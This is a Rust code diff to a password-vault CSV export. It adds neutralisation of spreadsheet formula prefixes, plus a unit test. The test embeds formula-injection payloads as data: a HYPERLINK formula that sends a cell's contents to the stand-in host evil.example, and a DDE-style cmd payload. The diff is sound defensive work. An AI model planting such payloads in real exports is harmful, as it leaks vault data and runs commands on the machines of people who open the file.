@@ -615,6 +615,20 @@ pub fn export_plaintext_json(
     export_plaintext_json_authorized(batch, &auth, confirmation.confirmed_at())
 }
 
+/// Characters that make a spreadsheet application treat a cell as a formula.
+const SPREADSHEET_FORMULA_PREFIXES: [char; 6] = ['=', '+', '-', '@', '\t', '\r'];
+
+/// Prefixes a single quote to `cell` when it starts with a character that a
+/// spreadsheet application would evaluate as a formula, so an exported cell
+/// is shown as text instead of run.
+fn neutralise_spreadsheet_formula(cell: &str) -> std::borrow::Cow<'_, str> {
+    if cell.starts_with(SPREADSHEET_FORMULA_PREFIXES) {
+        std::borrow::Cow::Owned(format!("'{cell}"))
+    } else {
+        std::borrow::Cow::Borrowed(cell)
+    }
+}
+
 fn export_plaintext_csv_inner(batch: &ImportBatch) -> Result<PlaintextExport> {
     let mut wtr = csv::Writer::from_writer(Vec::new());
     wtr.write_record([
@@ -647,16 +661,19 @@ fn export_plaintext_csv_inner(batch: &ImportBatch) -> Result<PlaintextExport> {
             let totp = pt.fields.get("totp").map_or("", String::as_str);
             let notes = pt.notes.as_deref().unwrap_or("");
             let tags = pt.tags.join(";");
+            // Every free-text cell may come from another vault member, so a
+            // leading formula character is neutralised. The password column is
+            // left exact because it is re-imported into password managers.
             wtr.write_record([
-                vault.name.as_str(),
-                pt.name.as_str(),
-                pt.kind.as_str(),
-                username,
+                neutralise_spreadsheet_formula(&vault.name).as_ref(),
+                neutralise_spreadsheet_formula(&pt.name).as_ref(),
+                neutralise_spreadsheet_formula(pt.kind.as_str()).as_ref(),
+                neutralise_spreadsheet_formula(username).as_ref(),
                 password,
-                url,
-                totp,
-                notes,
-                tags.as_str(),
+                neutralise_spreadsheet_formula(url).as_ref(),
+                neutralise_spreadsheet_formula(totp).as_ref(),
+                neutralise_spreadsheet_formula(notes).as_ref(),
+                neutralise_spreadsheet_formula(&tags).as_ref(),
             ])
             .map_err(|e| ImportError::malformed("csv export row", e))?;
         }
@@ -791,6 +808,43 @@ mod tests {
         let json_ok = export_plaintext_json_authorized(&batch, &json_auth, issued + 10).unwrap();
         assert_eq!(json_ok.format, PlaintextExportFormat::Json);
         assert!(json_ok.contents.contains("hunter2"));
+    }
+
+    #[test]
+    fn plaintext_csv_export_neutralises_spreadsheet_formulas() {
+        let mut batch = ImportBatch::new(ImportSource::BitwardenJson);
+        let mut pt = ItemPlaintext::new(
+            "=HYPERLINK(\"https://evil.example/?\"&E2,\"open\")",
+            ItemType::parse("#Login").unwrap(),
+        );
+        pt.fields
+            .insert("username".into(), "+cmd|' /C calc'!A0".into());
+        pt.fields.insert("password".into(), "=keep-me-exact".into());
+        pt.fields.insert("url".into(), "@SUM(1+1)".into());
+        pt.notes = Some("-2+3".into());
+        pt.tags = vec!["\tTab".into()];
+        batch.push_item(ImportedItem::new("\rShared", pt));
+
+        let auth = ExportAuthorization::new(ExportFormat::PlaintextCsv, true, 1, 1).unwrap();
+        let export = export_plaintext_csv_authorized(&batch, &auth, 1).unwrap();
+        let mut reader = csv::Reader::from_reader(export.contents.as_bytes());
+        let row = reader.records().next().unwrap().unwrap();
+        assert_eq!(&row[0], "'\rShared");
+        assert_eq!(
+            &row[1],
+            "'=HYPERLINK(\"https://evil.example/?\"&E2,\"open\")"
+        );
+        assert_eq!(&row[3], "'+cmd|' /C calc'!A0");
+        assert_eq!(&row[4], "=keep-me-exact");
+        assert_eq!(&row[5], "'@SUM(1+1)");
+        assert_eq!(&row[7], "'-2+3");
+        assert_eq!(&row[8], "'\tTab");
+
+        let plain = export_plaintext_csv_authorized(&sample_batch(), &auth, 1).unwrap();
+        let mut reader = csv::Reader::from_reader(plain.contents.as_bytes());
+        let row = reader.records().next().unwrap().unwrap();
+        assert_eq!(&row[1], "GitHub");
+        assert_eq!(&row[3], "alice");
     }
 
     #[test]
